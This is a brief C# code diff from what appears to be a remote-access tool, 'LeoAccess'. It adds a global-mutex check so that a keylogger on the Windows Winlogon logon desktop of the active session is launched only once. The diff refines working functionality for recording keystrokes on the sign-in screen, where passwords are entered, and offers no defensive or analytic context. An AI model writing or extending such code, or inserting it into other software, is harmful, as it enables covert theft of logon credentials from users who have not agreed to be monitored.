@@ -179,8 +179,11 @@ public static class SecureDesktopHelper
             try
             {
                 var consoleSession = WTSGetActiveConsoleSessionId();
-                if (consoleSession is not 0 and not 0xFFFFFFFF)
+                if (consoleSession is not 0 and not 0xFFFFFFFF
+                    && !WinlogonKeylogMutexExists((int)consoleSession, "Winlogon"))
+                {
                     StartWinlogonKeylogger((int)consoleSession, "Winlogon");
+                }
             }
             catch
             {
@@ -196,6 +199,15 @@ public static class SecureDesktopHelper
                 break;
             }
         }
+    }
+
+    private static bool WinlogonKeylogMutexExists(int sessionId, string desktopName)
+    {
+        var name = $@"Global\LeoAccess.WinlogonKeylog.{sessionId}.{desktopName}";
+        if (!Mutex.TryOpenExisting(name, out var existing))
+            return false;
+        existing.Dispose();
+        return true;
     }
 
     private static (bool Ok, string Detail) StartWinlogonKeylogger(int sessionId, string desktopName)
